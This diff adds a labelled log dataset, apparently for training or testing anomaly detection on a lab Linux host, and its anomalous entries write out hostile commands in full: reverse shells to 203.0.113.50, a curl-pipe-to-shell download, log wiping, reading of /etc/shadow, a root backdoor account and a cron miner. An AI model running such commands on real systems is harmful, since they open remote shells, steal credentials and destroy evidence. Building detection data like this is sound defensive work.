@@ -1,0 +1,40 @@
+{"line": "Nov 17 08:01:02 lab-pc01 sshd[1201]: Accepted publickey for alumno from 10.0.0.15 port 51234 ssh2", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 08:01:02 lab-pc01 sshd[1201]: pam_unix(sshd:session): session opened for user alumno by (uid=0)", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 08:15:40 lab-pc01 sshd[1330]: pam_unix(sshd:session): session closed for user alumno", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 08:20:11 lab-pc01 systemd-logind[612]: New session 14 of user alumno.", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 08:20:12 lab-pc01 systemd[1]: Started Session 14 of user alumno.", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 09:00:01 lab-pc01 sudo: profesor : TTY=pts/1 ; PWD=/home/profesor ; USER=root ; COMMAND=/usr/bin/apt update", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 09:05:33 lab-pc01 sudo: pam_unix(sudo:session): session opened for user root by profesor(uid=1001)", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 09:30:00 lab-pc01 systemd[1]: Starting Daily apt download activities...", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 09:30:05 lab-pc01 systemd[1]: apt-daily.service: Succeeded.", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 10:02:17 lab-pc01 sshd[1555]: Accepted password for profesor from 10.0.0.2 port 40111 ssh2", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 10:15:00 lab-pc01 NetworkManager[801]: <info> device (enp3s0): state change: activated", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 10:40:21 lab-pc01 kernel: [ 4021.1] usb 1-2: new high-speed USB device number 5 using xhci_hcd", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 11:00:00 lab-pc01 systemd[1]: logrotate.service: Succeeded.", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 11:10:09 lab-pc01 sshd[1700]: Received disconnect from 10.0.0.15 port 51234:11: disconnected by user", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 11:30:45 lab-pc01 sudo: profesor : TTY=pts/1 ; PWD=/home/profesor ; USER=root ; COMMAND=/usr/bin/systemctl restart apache2", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 12:00:03 lab-pc01 systemd-timesyncd[540]: Synchronized to time server 148.234.7.30:123 (ntp.uv.mx).", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 12:10:10 lab-pc01 dhclient[900]: DHCPACK of 10.0.0.31 from 10.0.0.1", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 12:45:00 lab-pc01 gdm-password][2100]: pam_unix(gdm-password:session): session opened for user alumno by (uid=0)", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 13:00:01 lab-pc01 systemd[1]: Started Clean php session files.", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 13:20:30 lab-pc01 sshd[2200]: Connection closed by 10.0.0.15 port 51300 [preauth]", "anomaly": false, "category": "routine"}
+{"line": "Nov 17 08:03:44 lab-pc01 sshd[2310]: Failed password for invalid user admin from 203.0.113.9 port 40222 ssh2", "anomaly": true, "category": "brute-force"}
+{"line": "Nov 17 08:03:46 lab-pc01 sshd[2310]: Failed password for root from 203.0.113.9 port 40224 ssh2", "anomaly": true, "category": "brute-force"}
+{"line": "Nov 17 08:03:49 lab-pc01 sshd[2312]: Failed password for invalid user oracle from 203.0.113.9 port 40230 ssh2", "anomaly": true, "category": "brute-force"}
+{"line": "Nov 17 08:04:00 lab-pc01 sshd[2315]: Invalid user test from 198.51.100.23 port 51000", "anomaly": true, "category": "brute-force"}
+{"line": "Nov 17 09:05:12 lab-pc01 sudo: alumno : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/alumno ; COMMAND=/bin/bash", "anomaly": true, "category": "privilege-escalation"}
+{"line": "Nov 17 09:06:01 lab-pc01 sudo: alumno : 3 incorrect password attempts ; TTY=pts/0 ; COMMAND=/bin/su", "anomaly": true, "category": "privilege-escalation"}
+{"line": "Nov 17 09:10:15 lab-pc01 bash[2500]: rm -rf /var/log/*", "anomaly": true, "category": "log-tampering"}
+{"line": "Nov 17 09:10:20 lab-pc01 bash[2500]: history -c && unset HISTFILE", "anomaly": true, "category": "log-tampering"}
+{"line": "Nov 17 09:11:00 lab-pc01 bash[2501]: truncate -s 0 /var/log/auth.log", "anomaly": true, "category": "log-tampering"}
+{"line": "Nov 17 10:20:31 lab-pc01 useradd[2600]: new user: name=backdoor, UID=0, GID=0, home=/home/backdoor, shell=/bin/bash", "anomaly": true, "category": "account-manipulation"}
+{"line": "Nov 17 10:21:02 lab-pc01 usermod[2602]: add 'alumno' to group 'sudo'", "anomaly": true, "category": "account-manipulation"}
+{"line": "Nov 17 10:22:45 lab-pc01 passwd[2610]: pam_unix(passwd:chauthtok): password changed for root", "anomaly": true, "category": "account-manipulation"}
+{"line": "Nov 17 11:00:12 lab-pc01 bash[2700]: bash -i >& /dev/tcp/203.0.113.50/4444 0>&1", "anomaly": true, "category": "reverse-shell"}
+{"line": "Nov 17 11:01:33 lab-pc01 bash[2705]: nc -e /bin/sh 203.0.113.50 9001", "anomaly": true, "category": "reverse-shell"}
+{"line": "Nov 17 11:30:20 lab-pc01 bash[2800]: chmod 777 /etc/shadow", "anomaly": true, "category": "privilege-escalation"}
+{"line": "Nov 17 11:45:10 lab-pc01 bash[2810]: cat /etc/shadow", "anomaly": true, "category": "credential-access"}
+{"line": "Nov 17 12:00:55 lab-pc01 bash[2900]: curl http://203.0.113.77/x.sh | sh", "anomaly": true, "category": "malware-execution"}
+{"line": "Nov 17 12:15:00 lab-pc01 sshd[3000]: Accepted password for root from 203.0.113.9 port 40300 ssh2", "anomaly": true, "category": "unauthorized-access"}
+{"line": "Nov 17 12:30:40 lab-pc01 crontab[3100]: (alumno) REPLACE (alumno) * * * * * /tmp/.hidden/miner", "anomaly": true, "category": "persistence"}
+{"line": "Nov 17 13:00:12 lab-pc01 kernel: [ 9921.4] audit: type=1400 apparmor=\"DENIED\" operation=\"exec\" profile=\"/usr/sbin/sshd\" name=\"/tmp/.x\"", "anomaly": true, "category": "policy-violation"}
